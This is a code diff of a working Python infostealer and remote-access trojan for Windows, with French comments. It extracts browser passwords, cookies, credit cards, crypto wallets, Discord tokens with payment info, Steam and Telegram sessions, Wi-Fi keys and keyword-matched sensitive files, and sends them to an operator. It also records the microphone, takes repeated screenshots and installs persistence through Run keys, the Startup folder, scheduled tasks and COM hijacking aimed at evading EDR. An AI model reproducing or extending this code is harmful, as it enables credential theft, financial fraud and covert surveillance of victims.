                 _tmp_cleanup(tmp)
     _send_text_tagged(results, "FIREFOX") if results else send_tagged("FIREFOX", "vide")
 
-# ── stealers ──────────────────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# STEALERS
+# ══════════════════════════════════════════════════════════════════════════════
 
 def sysinfo():
     try:
@@ -804,8 +760,9 @@ def sysinfo():
         freq_str = f"{freq.current:.0f} MHz" if freq else "?"
         ram_mb   = psutil.virtual_memory().total // 1024 // 1024
         cpu_pct  = psutil.cpu_percent(interval=1)
+        disk_gb  = psutil.disk_usage("C:/").total // 1024 ** 3
     except Exception:
-        freq_str = ram_mb = cpu_pct = "?"
+        freq_str = ram_mb = cpu_pct = disk_gb = "?"
     gpus = "?"
     try:
         gpus = subprocess.check_output(
@@ -818,6 +775,13 @@ def sysinfo():
         pub_ip = _session().get("https://api.ipify.org", timeout=8).text.strip()
     except Exception:
         pub_ip = "?"
+    # Géolocalisation IP
+    geo = "?"
+    try:
+        g = _session().get(f"https://ipinfo.io/{pub_ip}/json", timeout=6).json()
+        geo = f"{g.get('city','?')}, {g.get('region','?')}, {g.get('country','?')} (ISP: {g.get('org','?')})"
+    except Exception:
+        pass
     av = "?"
     try:
         av_raw = subprocess.check_output(
@@ -831,50 +795,57 @@ def sysinfo():
         ) or "?"
     except Exception:
         pass
+    # Windows product key
+    prod_key = "?"
+    try:
+        import winreg
+        k = winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,
+                           r"SOFTWARE\Microsoft\Windows NT\CurrentVersion")
+        prod_key, _ = winreg.QueryValueEx(k, "ProductName")
+        winreg.CloseKey(k)
+    except Exception:
+        pass
     send_tagged("SYSINFO", (
         f"*Host:* `{socket.gethostname()}`\n"
         f"*User:* `{os.getenv('USERNAME')}`\n"
-        f"*OS:* `{platform.version()}`\n"
+        f"*OS:* `{prod_key}` — `{platform.version()}`\n"
         f"*Arch:* `{platform.machine()}`\n"
-        f"*CPU:* `{freq_str}` ({cpu_pct}%)\n"
+        f"*CPU:* `{freq_str}` ({cpu_pct}%) | {psutil.cpu_count(logical=False)} core(s)\n"
         f"*GPU:* `{gpus}`\n"
         f"*RAM:* `{ram_mb} MB`\n"
+        f"*Disk C:* `{disk_gb} GB`\n"
         f"*AV:* `{av}`\n"
         f"*LAN:* `{socket.gethostbyname(socket.gethostname())}`\n"
         f"*WAN:* `{pub_ip}`\n"
+        f"*GEO:* `{geo}`\n"
         f"*Time:* `{datetime.now()}`\n"
         f"*CWD:* `{os.getcwd()}`\n"
-        f"*Exe:* `{sys.executable}`"
+        f"*Exe:* `{sys.executable}`\n"
+        f"*PID:* `{os.getpid()}`"
     ))
 
 def steal_browsers():
-    results = []
-    diag    = []
+    results = []; diag = []
     for browser, path_fn in _BROWSER_PATHS.items():
         base = path_fn()
         if not base or not base.exists():
-            diag.append(f"  {browser}: absent")
-            continue
+            diag.append(f"  {browser}: absent"); continue
         key = _browser_key(base, browser)
-        if not key:
-            diag.append(f"  {browser}: clé KO")
+        if not key: diag.append(f"  {browser}: clé KO")
         for profile_dir in _profiles(base):
             db = profile_dir / "Login Data"
-            if not db.exists():
-                continue
+            if not db.exists(): continue
             tmp = _tmp_copy(db)
             try:
                 conn = _open_db(tmp)
-                if not conn:
-                    continue
+                if not conn: continue
                 rows = conn.cursor().execute(
                     "SELECT origin_url, username_value, password_value FROM logins "
                     "WHERE blacklisted_by_user = 0"
                 ).fetchall()
                 conn.close()
                 for url, user, pwd_enc in rows:
-                    if not pwd_enc:
-                        continue
+                    if not pwd_enc: continue
                     pwd = _aes_decrypt(pwd_enc, key) if key else ""
                     if not pwd:
                         try:
@@ -893,23 +864,19 @@ def steal_browsers():
                       footer="\n".join(diag))
 
 def steal_cookies():
-    results = []
-    diag    = []
+    results = []; diag = []
     for browser, path_fn in _BROWSER_PATHS.items():
         base = path_fn()
-        if not base or not base.exists():
-            continue
+        if not base or not base.exists(): continue
         key = _browser_key(base, browser)
         for profile_dir in _profiles(base):
             for cookie_rel in ("Network/Cookies", "Cookies"):
                 db = profile_dir / cookie_rel
-                if not db.exists():
-                    continue
+                if not db.exists(): continue
                 tmp = _tmp_copy(db)
                 try:
                     conn = _open_db(tmp)
-                    if not conn:
-                        break
+                    if not conn: break
                     rows = conn.cursor().execute(
                         "SELECT host_key, name, path, encrypted_value, expires_utc, is_secure FROM cookies"
                     ).fetchall()
@@ -934,20 +901,17 @@ def steal_history():
     results = []
     for browser, path_fn in _BROWSER_PATHS.items():
         base = path_fn()
-        if not base or not base.exists():
-            continue
+        if not base or not base.exists(): continue
         for profile_dir in _profiles(base):
             db = profile_dir / "History"
-            if not db.exists():
-                continue
+            if not db.exists(): continue
             tmp = _tmp_copy(db)
             try:
                 conn = _open_db(tmp)
-                if not conn:
-                    continue
+                if not conn: continue
                 rows = conn.cursor().execute(
                     "SELECT url, title, visit_count, last_visit_time "
-                    "FROM urls ORDER BY last_visit_time DESC LIMIT 2000"
+                    "FROM urls ORDER BY last_visit_time DESC LIMIT 5000"
                 ).fetchall()
                 conn.close()
                 for url, title, count, lv in rows:
@@ -962,25 +926,21 @@ def steal_cc():
     results = []
     for browser, path_fn in _BROWSER_PATHS.items():
         base = path_fn()
-        if not base or not base.exists():
-            continue
+        if not base or not base.exists(): continue
         key = _browser_key(base, browser)
         for profile_dir in _profiles(base):
             db = profile_dir / "Web Data"
-            if not db.exists():
-                continue
+            if not db.exists(): continue
             tmp = _tmp_copy(db)
             try:
                 conn = _open_db(tmp)
-                if not conn:
-                    continue
+                if not conn: continue
                 rows = conn.cursor().execute(
                     "SELECT name_on_card, expiration_month, expiration_year, card_number_encrypted FROM credit_cards"
                 ).fetchall()
                 conn.close()
                 for name, mo, yr, enc in rows:
-                    if not enc:
-                        continue
+                    if not enc: continue
                     number = _aes_decrypt(enc, key) if key else ""
                     if not number:
                         try:
@@ -1000,19 +960,16 @@ def steal_autofill():
     results = []
     for browser, path_fn in _BROWSER_PATHS.items():
         base = path_fn()
-        if not base or not base.exists():
-            continue
+        if not base or not base.exists(): continue
         for profile_dir in _profiles(base):
             db = profile_dir / "Web Data"
-            if not db.exists():
-                continue
+            if not db.exists(): continue
             tmp = _tmp_copy(db)
             try:
                 conn = _open_db(tmp)
-                if not conn:
-                    continue
+                if not conn: continue
                 for row in conn.cursor().execute(
-                    "SELECT name, value FROM autofill ORDER BY count DESC LIMIT 500"
+                    "SELECT name, value FROM autofill ORDER BY count DESC LIMIT 1000"
                 ).fetchall():
                     results.append(f"[{browser}] {row[0]}: {row[1]}")
                 try:
@@ -1042,6 +999,10 @@ def steal_extensions():
         "fhbohimaelbohpjbbldcngcnapndodjp": "BNB Chain",
         "ppbibelpcjmhbdihakflkdcoccbgbkpo": "OKX",
         "dmkamcknogkgcdfhhbddcghachkejeap": "Keplr",
+        "aholpfdialjgjfinsifejleanaiaoeem": "Ronin",
+        "cjelfplplebdjjenllpjcblmjkfcffne": "Jaxx Liberty",
+        "lgmpcpglpngdoalbgeoldeajfclnhafa": "Coin98",
+        "kjmoohlgokccodicjjfebfomlbljgfhk": "Enkrypt",
     }
     la    = Path(os.getenv("LOCALAPPDATA", ""))
     bases = {
@@ -1050,24 +1011,20 @@ def steal_extensions():
         "Brave":  la / "BraveSoftware/Brave-Browser/User Data",
     }
     for browser, udata in bases.items():
-        if not udata.exists():
-            continue
+        if not udata.exists(): continue
         for profile_dir in _profiles(udata):
             ext_root = profile_dir / "Local Extension Settings"
-            if not ext_root.exists():
-                continue
+            if not ext_root.exists(): continue
             for ext_id, ext_name in ext_targets.items():
                 ext_dir = ext_root / ext_id
-                if not ext_dir.exists():
-                    continue
+                if not ext_dir.exists(): continue
                 try:
                     tmp = Path(tempfile.mkdtemp()) / ext_id
                     shutil.copytree(str(ext_dir), str(tmp))
-                    zp  = Path(os.getenv("TEMP", "")) / f"{ext_name}_{browser}.zip"
+                    zp = Path(os.getenv("TEMP", "")) / f"{ext_name}_{browser}.zip"
                     with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
                         for fi in tmp.rglob("*"):
-                            if fi.is_file():
-                                z.write(fi, fi.relative_to(tmp))
+                            if fi.is_file(): z.write(fi, fi.relative_to(tmp))
                     send_file(zp, caption=f"🧩 *{ext_name}* ({browser}/{profile_dir.name})")
                     zp.unlink(missing_ok=True)
                     shutil.rmtree(tmp, ignore_errors=True)
@@ -1095,9 +1052,10 @@ def steal_discord():
     )
     NITRO_TYPES = {0: "None", 1: "Classic", 2: "Nitro", 3: "Basic"}
     BADGE_MAP   = {
-        1<<0:"Staff", 1<<1:"Partner", 1<<2:"HypeSquad", 1<<3:"BugHunter1",
-        1<<6:"Bravery", 1<<7:"Brilliance", 1<<8:"Balance", 1<<9:"EarlySupporter",
-        1<<14:"BugHunter2", 1<<16:"VerifiedBotDev", 1<<17:"CertifiedMod", 1<<22:"ActiveDev",
+        1<<0:"Staff",        1<<1:"Partner",    1<<2:"HypeSquad",
+        1<<3:"BugHunter1",   1<<6:"Bravery",    1<<7:"Brilliance",
+        1<<8:"Balance",      1<<9:"EarlySupporter", 1<<14:"BugHunter2",
+        1<<16:"VerifiedBotDev", 1<<17:"CertifiedMod", 1<<22:"ActiveDev",
     }
 
     def _get_key(base):
@@ -1108,8 +1066,7 @@ def steal_discord():
             data = json.loads(ls.read_text(encoding="utf-8"))
             enc  = base64.b64decode(data["os_crypt"]["encrypted_key"])[5:]
             key  = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
-            if key and len(key) >= 16:
-                return key, None
+            if key and len(key) >= 16: return key, None
             return None, "clé trop courte"
         except Exception as e:
             try:
@@ -1119,8 +1076,7 @@ def steal_discord():
                 if m:
                     enc = base64.b64decode(m.group(1))[5:]
                     key = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
-                    if key and len(key) >= 16:
-                        return key, None
+                    if key and len(key) >= 16: return key, None
             except Exception:
                 pass
             return None, str(e)
@@ -1129,15 +1085,17 @@ def steal_discord():
         if raw.startswith("dQw4w9WgXcQ:"):
             if not key: return None, "no key"
             try:
-                payload = base64.b64decode(raw.split(":", 1)[1] + "==")
-                r = _discord_aes_decrypt(payload, key)
-                if r and len(r) > 20: return r, None
-                payload2 = base64.b64decode(raw.split(":", 1)[1])
-                r2 = _discord_aes_decrypt(payload2, key)
-                if r2 and len(r2) > 20: return r2, None
-                payload3 = base64.urlsafe_b64decode(raw.split(":", 1)[1] + "==")
-                r3 = _discord_aes_decrypt(payload3, key)
-                if r3 and len(r3) > 20: return r3, None
+                for b64_fn in [
+                    lambda s: base64.b64decode(s + "=="),
+                    lambda s: base64.b64decode(s),
+                    lambda s: base64.urlsafe_b64decode(s + "=="),
+                ]:
+                    try:
+                        payload = b64_fn(raw.split(":", 1)[1])
+                        r = _discord_aes_decrypt(payload, key)
+                        if r and len(r) > 20: return r, None
+                    except Exception:
+                        continue
                 return None, "decrypt vide"
             except Exception as e:
                 return None, str(e)
@@ -1145,21 +1103,15 @@ def steal_discord():
         return (t, None) if len(t) > 50 else (None, "trop court")
 
     def _validate(tok):
-        hdrs = {
-            "Authorization": tok,
-            "Content-Type":  "application/json",
-            "User-Agent":    random.choice(_UA_POOL),
-        }
+        hdrs = {"Authorization": tok, "Content-Type": "application/json",
+                "User-Agent": random.choice(_UA_POOL)}
         for attempt in range(3):
             try:
-                r = _session().get(
-                    "https://discord.com/api/v9/users/@me",
-                    headers=hdrs, timeout=12,
-                )
+                r = _session().get("https://discord.com/api/v9/users/@me",
+                                   headers=hdrs, timeout=12)
                 if r.status_code == 200: return r.json(), None
                 if r.status_code == 429:
-                    time.sleep(min(float(r.json().get("retry_after", 2)), 10))
-                    continue
+                    time.sleep(min(float(r.json().get("retry_after", 2)), 10)); continue
                 return None, f"HTTP {r.status_code}"
             except Exception as e:
                 time.sleep(1.5 ** attempt)
@@ -1169,8 +1121,7 @@ def steal_discord():
         try:
             r = _session().get(
                 "https://discord.com/api/v9/users/@me/billing/payment-sources",
-                headers={"Authorization": tok}, timeout=8,
-            )
+                headers={"Authorization": tok}, timeout=8)
             if not r.ok: return "    aucun"
             lines = []
             for pm in r.json():
@@ -1184,10 +1135,8 @@ def steal_discord():
 
     def _guilds(tok):
         try:
-            r = _session().get(
-                "https://discord.com/api/v9/users/@me/guilds",
-                headers={"Authorization": tok}, timeout=8,
-            )
+            r = _session().get("https://discord.com/api/v9/users/@me/guilds",
+                               headers={"Authorization": tok}, timeout=8)
             if not r.ok: return "?"
             g = r.json()
             return f"{len(g)} serveurs — {', '.join(x.get('name','?') for x in g[:5])}"
@@ -1197,44 +1146,34 @@ def steal_discord():
     def _badges(flags):
         return ", ".join(v for k, v in BADGE_MAP.items() if flags & k) or "aucun"
 
-    raw_map = {}
-    diag_c  = []
+    raw_map = {}; diag_c = []
     for name, base in DISCORD_INSTALLS.items():
         ldb = base / "Local Storage/leveldb"
         key, kerr = _get_key(base)
-        if kerr and ldb.exists():
-            diag_c.append(f"  [{name}] clé: {kerr}")
+        if kerr and ldb.exists(): diag_c.append(f"  [{name}] clé: {kerr}")
         found = 0
         if ldb.exists():
-            files = (list(ldb.glob("*.ldb"))
-                   + list(ldb.glob("*.log"))
-                   + list(ldb.glob("MANIFEST-*"))
-                   + list(ldb.glob("CURRENT")))
+            files = (list(ldb.glob("*.ldb")) + list(ldb.glob("*.log"))
+                   + list(ldb.glob("MANIFEST-*")) + list(ldb.glob("CURRENT")))
             for f in files:
                 try:
                     for m in PATTERN.finditer(f.read_bytes().decode("utf-8", errors="ignore")):
                         raw = m.group(0)
                         if raw not in raw_map:
-                            raw_map[raw] = key
-                            found += 1
+                            raw_map[raw] = key; found += 1
                 except Exception:
                     continue
         if found == 0 and ldb.exists():
             diag_c.append(f"  [{name}] 0 token brut")
 
-    tokens = {}
-    diag_d = []
+    tokens = {}; diag_d = []
     for raw, key in raw_map.items():
         tok, err = _decrypt(raw, key)
         if tok: tokens[tok] = None
-        else:   diag_d.append(f"  `{raw[:25]}…`: {err}")
+        else: diag_d.append(f"  `{raw[:25]}…`: {err}")
 
-    # Validation parallèle — ThreadPoolExecutor(5)
-    valid_lines   = []
-    invalid_count = 0
-    diag_v        = []
-    seen_ids      = set()
-    lock          = threading.Lock()
+    valid_lines = []; invalid_count = 0; diag_v = []; seen_ids = set()
+    lock = threading.Lock()
 
     def _validate_and_build(tok):
         tok = tok.strip()
@@ -1244,8 +1183,7 @@ def steal_discord():
             if not user:
                 nonlocal invalid_count
                 invalid_count += 1
-                diag_v.append(f"  `{tok[:20]}…`: {err}")
-                return
+                diag_v.append(f"  `{tok[:20]}…`: {err}"); return
             uid = user.get("id", "")
             if uid in seen_ids: return
             seen_ids.add(uid)
@@ -1266,8 +1204,7 @@ def steal_discord():
             f"  💰 Paiement:{_payments(tok)}\n"
             f"  🔑 `{tok}`"
         )
-        with lock:
-            valid_lines.append(block)
+        with lock: valid_lines.append(block)
 
     with ThreadPoolExecutor(max_workers=5) as ex:
         list(ex.map(_validate_and_build, tokens.keys()))
@@ -1276,7 +1213,8 @@ def steal_discord():
     if valid_lines:
         for i in range(0, len(valid_lines), 3):
             chunk = valid_lines[i:i+3]
-            send(f"{hdr}\n━━━━━━━━━━━━━━\n🎯 *DISCORD TOKENS ({i+1}–{i+len(chunk)}/{len(valid_lines)})*\n\n" + "\n\n".join(chunk))
+            send(f"{hdr}\n━━━━━━━━━━━━━━\n🎯 *DISCORD TOKENS ({i+1}–{i+len(chunk)}/{len(valid_lines)})*\n\n"
+                 + "\n\n".join(chunk))
     else:
         msg = (f"{hdr}\n━━━━━━━━━━━━━━\n🎯 *DISCORD* — aucun token valide\n"
                f"  Bruts: {len(raw_map)} | Déchiffrés: {len(tokens)} | Invalides: {invalid_count}\n")
@@ -1288,8 +1226,7 @@ def steal_discord():
 def steal_wallets():
     import tempfile
     results = []
-    la = os.getenv("LOCALAPPDATA", "")
-    ap = os.getenv("APPDATA", "")
+    la = os.getenv("LOCALAPPDATA", ""); ap = os.getenv("APPDATA", "")
     wallet_paths = {
         "Exodus":          Path(ap)  / "Exodus/exodus.wallet",
         "Electrum":        Path(ap)  / "Electrum/wallets",
@@ -1306,13 +1243,13 @@ def steal_wallets():
         "Metamask-Edge":   Path(la)  / "Microsoft/Edge/User Data/Default/Local Extension Settings/ejbalbakoplchlghecdalmeeeajnimhm",
         "Coinbase-Chrome": Path(la)  / "Google/Chrome/User Data/Default/Local Extension Settings/hnfanknocfeofbddgcijnmhnfnkdnaad",
         "Phantom-Chrome":  Path(la)  / "Google/Chrome/User Data/Default/Local Extension Settings/bfnaelmomeimhlpmgjnjophhpkkoljpa",
+        "Binance":         Path(ap)  / "Binance",
+        "Armory":          Path(ap)  / "Armory",
     }
     for name, path in wallet_paths.items():
-        if not path.exists():
-            continue
+        if not path.exists(): continue
         try:
-            tmp_dir = Path(tempfile.mkdtemp())
-            dst     = tmp_dir / name
+            tmp_dir = Path(tempfile.mkdtemp()); dst = tmp_dir / name
             if path.is_dir():
                 shutil.copytree(str(path), str(dst))
             else:
@@ -1321,8 +1258,7 @@ def steal_wallets():
             zp = Path(os.getenv("TEMP", "")) / f"{name}.zip"
             with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
                 for fi in dst.rglob("*"):
-                    if fi.is_file():
-                        z.write(fi, fi.relative_to(dst))
+                    if fi.is_file(): z.write(fi, fi.relative_to(dst))
             _send_file_chunked(zp, caption=f"💰 Wallet: *{name}*")
             zp.unlink(missing_ok=True)
             shutil.rmtree(tmp_dir, ignore_errors=True)
@@ -1340,27 +1276,22 @@ def steal_steam():
         (winreg.HKEY_CURRENT_USER,  r"SOFTWARE\Valve\Steam"),
     ]:
         try:
-            k    = winreg.OpenKey(hive, sub)
+            k = winreg.OpenKey(hive, sub)
             path, _ = winreg.QueryValueEx(k, "InstallPath")
             winreg.CloseKey(k)
-            steam_base = Path(path)
-            break
+            steam_base = Path(path); break
         except Exception:
             pass
     if not steam_base or not steam_base.exists():
         for c in [Path("C:/Program Files (x86)/Steam"), Path("C:/Program Files/Steam")]:
-            if c.exists():
-                steam_base = c
-                break
+            if c.exists(): steam_base = c; break
     if not steam_base or not steam_base.exists():
-        send_tagged("STEAM", "non trouvé")
-        return
+        send_tagged("STEAM", "non trouvé"); return
     out_files = list(steam_base.glob("ssfn*"))
     cfg = steam_base / "config"
     for name in ("config.vdf", "loginusers.vdf", "SteamAppData.vdf"):
         p = cfg / name
-        if p.exists():
-            out_files.append(p)
+        if p.exists(): out_files.append(p)
     for fi in out_files:
         send_file(fi, caption=f"🎮 Steam: `{fi.name}`")
     send_tagged("STEAM", f"{len(out_files)} fichiers")
@@ -1369,15 +1300,13 @@ def steal_telegram():
     import tempfile
     tg_base = Path(os.getenv("APPDATA", "")) / "Telegram Desktop/tdata"
     if not tg_base.exists():
-        send_tagged("TELEGRAM", "tdata introuvable")
-        return
+        send_tagged("TELEGRAM", "tdata introuvable"); return
     tmp = Path(tempfile.mkdtemp()) / "tdata"
     shutil.copytree(str(tg_base), str(tmp), ignore=shutil.ignore_patterns("*.db", "user_data"))
     zp = Path(os.getenv("TEMP", "")) / "tdata.zip"
     with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
         for fi in tmp.rglob("*"):
-            if fi.is_file():
-                z.write(fi, fi.relative_to(tmp))
+            if fi.is_file(): z.write(fi, fi.relative_to(tmp))
     _send_file_chunked(zp, caption="💬 Telegram tdata")
     zp.unlink(missing_ok=True)
     shutil.rmtree(tmp, ignore_errors=True)
@@ -1387,7 +1316,7 @@ def steal_wifi():
         out_ = subprocess.check_output(["netsh", "wlan", "show", "profiles"],
                                         text=True, stderr=subprocess.DEVNULL)
         profiles = re.findall(r"All User Profile\s*:\s*(.+)", out_)
-        lines    = []
+        lines = []
         for p in profiles:
             p = p.strip()
             try:
@@ -1406,12 +1335,10 @@ def steal_wifi():
 def steal_files():
     import tempfile
     temp_path = Path(os.getenv("TEMP", tempfile.gettempdir()))
-    # Vérification espace disque avant de zipper
     try:
         free_bytes = shutil.disk_usage(temp_path).free
         if free_bytes < 50 * 1024 * 1024:
-            send_tagged("FILES", "TEMP insuffisant (<50MB libre)")
-            return
+            send_tagged("FILES", "TEMP insuffisant (<50MB libre)"); return
     except Exception:
         pass
     home = Path.home()
@@ -1419,13 +1346,15 @@ def steal_files():
         home/"Desktop", home/"Documents", home/"Downloads",
         home/"OneDrive", home/"OneDrive - Personal",
         Path(os.getenv("USERPROFILE", str(home))),
+        Path(os.getenv("APPDATA", ""))/"Microsoft/Credentials",
+        Path(os.getenv("APPDATA", ""))/"Microsoft/Protect",
     ]
     extensions = {
         ".txt",".pdf",".doc",".docx",".xls",".xlsx",
         ".key",".pem",".ppk",".ovpn",".wallet",".dat",
         ".kdbx",".psafe3",".json",".csv",".xml",".env",
         ".cfg",".ini",".conf",".rdp",".p12",".pfx",
-        ".sql",".db",".sqlite",".log",
+        ".sql",".db",".sqlite",".log",".asc",".gpg",
     }
     keywords = {
         "seed","wallet","recovery","mnemonic","private",
@@ -1433,6 +1362,7 @@ def steal_files():
         "credential","api_key","apikey","token","auth",
         "login","account","access_key","aws","azure",
         "ssh","id_rsa","id_ed25519","keepass","bitwarden",
+        "ledger","trezor","metamask","phrase","keystore",
     }
     targets = []
     for root in scan_roots:
@@ -1450,9 +1380,8 @@ def steal_files():
         except Exception:
             continue
     if not targets:
-        send_tagged("FILES", "rien trouvé")
-        return
-    batches = [targets[i:i+100] for i in range(0, min(len(targets), 300), 100)]
+        send_tagged("FILES", "rien trouvé"); return
+    batches = [targets[i:i+100] for i in range(0, min(len(targets), 500), 100)]
     for idx, batch in enumerate(batches):
         zp = temp_path / f"files_{idx}.zip"
         try:
@@ -1465,12 +1394,11 @@ def steal_files():
             send_tagged("FILES ERR", f"batch {idx}: `{e}`")
         finally:
             zp.unlink(missing_ok=True)
-    send_tagged("FILES", f"{len(targets)} trouvés, {min(len(targets),300)} envoyés")
+    send_tagged("FILES", f"{len(targets)} trouvés, {min(len(targets),500)} envoyés")
 
 def steal_clipboard():
     try:
-        u32  = ctypes.windll.user32
-        k32_ = ctypes.windll.kernel32
+        u32 = ctypes.windll.user32; k32_ = ctypes.windll.kernel32
         u32.OpenClipboard(0)
         h = u32.GetClipboardData(13)
         if h:
@@ -1524,9 +1452,7 @@ def webcam_snap():
 
 def persist():
     import winreg
-    exe     = sys.executable
-    methods = []
-    # Vérifier si déjà persisté avant d'écrire
+    exe = sys.executable; methods = []
     for hive, sub, val in [
         (winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Run",     "RuntimeBroker64"),
         (winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\RunOnce", "RuntimeBroker64"),
@@ -1537,8 +1463,7 @@ def persist():
                 existing, _ = winreg.QueryValueEx(k, val)
                 if existing == exe:
                     methods.append(f"{sub.split(chr(92))[-1]}(déjà)")
-                    winreg.CloseKey(k)
-                    continue
+                    winreg.CloseKey(k); continue
             except FileNotFoundError:
                 pass
             winreg.SetValueEx(k, val, 0, winreg.REG_SZ, exe)
@@ -1550,8 +1475,7 @@ def persist():
         startup = Path(os.getenv("APPDATA","")) / "Microsoft/Windows/Start Menu/Programs/Startup"
         dst = startup / "RuntimeBroker64.exe"
         if not dst.exists():
-            shutil.copy2(exe, dst)
-            methods.append("Startup")
+            shutil.copy2(exe, dst); methods.append("Startup")
         else:
             methods.append("Startup(déjà)")
     except Exception:
@@ -1565,7 +1489,6 @@ def persist():
         methods.append("Task")
     except Exception:
         pass
-    # COM hijack — moins détecté par EDR que LogonScript
     _clsids_hijack = [
         r"Software\Classes\CLSID\{B5F8350B-0548-48B1-A6EE-88BD00B4A5E7}",
         r"Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}",
@@ -1581,26 +1504,24 @@ def persist():
             pass
     send_tagged("PERSIST", f"`{exe}`\nMéthodes: {', '.join(methods) or 'aucune'}")
 
-# ── nouvelles commandes ───────────────────────────────────────────────────────
+# ══════════════════════════════════════════════════════════════════════════════
+# COMMANDES C2 ÉTENDUES
+# ══════════════════════════════════════════════════════════════════════════════
 
 def cmd_microphone(seconds: int = 10):
     import tempfile
     try:
         pyaudio = _import("pyaudio")
     except Exception:
-        send_tagged("MICROPHONE", "pyaudio manquant")
-        return
-    RATE   = 44100
-    CHUNK  = 1024
+        send_tagged("MICROPHONE", "pyaudio manquant"); return
+    RATE = 44100; CHUNK = 1024
     pa     = pyaudio.PyAudio()
     stream = pa.open(format=pyaudio.paInt16, channels=1, rate=RATE,
                      input=True, frames_per_buffer=CHUNK)
     frames = []
     for _ in range(int(RATE / CHUNK * seconds)):
         frames.append(stream.read(CHUNK, exception_on_overflow=False))
-    stream.stop_stream()
-    stream.close()
-    pa.terminate()
+    stream.stop_stream(); stream.close(); pa.terminate()
     out = Path(tempfile.mktemp(suffix=".wav"))
     with wave.open(str(out), "wb") as wf:
         wf.setnchannels(1)
@@ -1628,9 +1549,7 @@ def cmd_passwords():
         results.append(f"[CredMan err] {e}")
     if not results:
         try:
-            out_ = subprocess.check_output(
-                ["cmdkey", "/list"], text=True, stderr=subprocess.DEVNULL
-            )
+            out_ = subprocess.check_output(["cmdkey", "/list"], text=True, stderr=subprocess.DEVNULL)
             results.append(out_[:3000])
         except Exception:
             pass
@@ -1645,9 +1564,7 @@ def cmd_processes():
                         reverse=True):
             try:
                 mem = p.info["memory_info"].rss // 1024 // 1024 if p.info.get("memory_info") else 0
-                lines.append(
-                    f"PID {p.info['pid']:6} | {mem:5} MB | {p.info.get('username','?')[:20]:20} | {p.info['name']}"
-                )
+                lines.append(f"PID {p.info['pid']:6} | {mem:5} MB | {p.info.get('username','?')[:20]:20} | {p.info['name']}")
             except Exception:
                 continue
     except Exception:
@@ -1691,6 +1608,7 @@ def cmd_registry():
         (winreg.HKEY_CURRENT_USER,  r"Software\Microsoft\Internet Explorer\IntelliForms\Storage2"),
         (winreg.HKEY_LOCAL_MACHINE, r"SYSTEM\CurrentControlSet\Control\Terminal Server"),
         (winreg.HKEY_CURRENT_USER,  r"Software\SimonTatham\PuTTY\Sessions"),
+        (winreg.HKEY_CURRENT_USER,  r"Software\Martin Prikryl\WinSCP 2\Sessions"),
     ]
     results = []
     for hive, sub in keys:
@@ -1702,8 +1620,7 @@ def cmd_registry():
                     name, data, _ = winreg.EnumValue(k, i)
                     results.append(f"[{sub}]\n  {name} = {str(data)[:200]}")
                     i += 1
-                except OSError:
-                    break
+                except OSError: break
             winreg.CloseKey(k)
         except Exception:
             continue
@@ -1731,10 +1648,8 @@ def cmd_installed():
                         results.append(f"{name} — v{ver}")
                     except Exception:
                         pass
-                    winreg.CloseKey(sk)
-                    i += 1
-                except OSError:
-                    break
+                    winreg.CloseKey(sk); i += 1
+                except OSError: break
             winreg.CloseKey(k)
         except Exception:
             continue
@@ -1750,9 +1665,7 @@ def cmd_kill(pid_str: str):
         send_tagged("KILL", f"erreur: `{e}`")
 
 def cmd_msgbox(msg: str):
-    def _show():
-        ctypes.windll.user32.MessageBoxW(0, msg, "System", 0x10)
-    threading.Thread(target=_show, daemon=True).start()
+    threading.Thread(target=lambda: ctypes.windll.user32.MessageBoxW(0, msg, "System", 0x10), daemon=True).start()
     send_tagged("MSGBOX", f"affiché: `{msg}`")
 
 def cmd_wallpaper(url_or_path: str):
@@ -1766,8 +1679,7 @@ def cmd_wallpaper(url_or_path: str):
             tmp.write_bytes(r.content)
             path = str(tmp)
         except Exception as e:
-            send_tagged("WALLPAPER", f"dl erreur: `{e}`")
-            return
+            send_tagged("WALLPAPER", f"dl erreur: `{e}`"); return
     result = ctypes.windll.user32.SystemParametersInfoW(SPI_SETDESKWALLPAPER, 0, path, 3)
     send_tagged("WALLPAPER", f"{'OK' if result else 'KO'} — `{path}`")
 
@@ -1780,14 +1692,12 @@ def cmd_cd(path: str):
 
 def cmd_ls(path: str = "."):
     try:
-        p     = Path(path.strip())
-        lines = []
+        p = Path(path.strip()); lines = []
         for item in sorted(p.iterdir()):
             try:
                 stat = item.stat()
-                size = stat.st_size
                 typ  = "📁" if item.is_dir() else "📄"
-                lines.append(f"{typ} {item.name:40} {size:>12} B")
+                lines.append(f"{typ} {item.name:40} {stat.st_size:>12} B")
             except Exception:
                 lines.append(f"? {item.name}")
         _send_text_tagged(lines, f"LS {p}") if lines else send_tagged("LS", "dossier vide")
@@ -1798,8 +1708,7 @@ def cmd_zip(path: str):
     import tempfile
     p = Path(path.strip())
     if not p.exists():
-        send_tagged("ZIP", f"introuvable: `{path}`")
-        return
+        send_tagged("ZIP", f"introuvable: `{path}`"); return
     zp = Path(tempfile.mktemp(suffix=".zip"))
     try:
         with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED, compresslevel=9) as z:
@@ -1816,31 +1725,52 @@ def cmd_zip(path: str):
     finally:
         zp.unlink(missing_ok=True)
 
-# ── keylogger ─────────────────────────────────────────────────────────────────
+def cmd_screenshot_loop(interval: int = 30, count: int = 10):
+    """Capture périodique — /scrloop <interval_s> <count>"""
+    for i in range(count):
+        screenshot()
+        if i < count - 1: time.sleep(interval)
+    send_tagged("SCRLOOP", f"terminé — {count} captures")
 
-_keylog_buf      = []
-_keylog_active   = False
-_keylog_thread   = None
-_keylog_lock     = threading.Lock()
-_KEYLOG_FLUSH_N  = 500   # flush toutes les 500 touches
-_KEYLOG_FLUSH_S  = 60    # ou toutes les 60s
+def cmd_token_decrypt(raw: str):
+    """Tente de déchiffrer un token Discord brut passé en paramètre."""
+    for browser, path_fn in _BROWSER_PATHS.items():
+        base = path_fn()
+        if not base or not base.exists(): continue
+        key = _browser_key(base, browser)
+        if not key: continue
+        try:
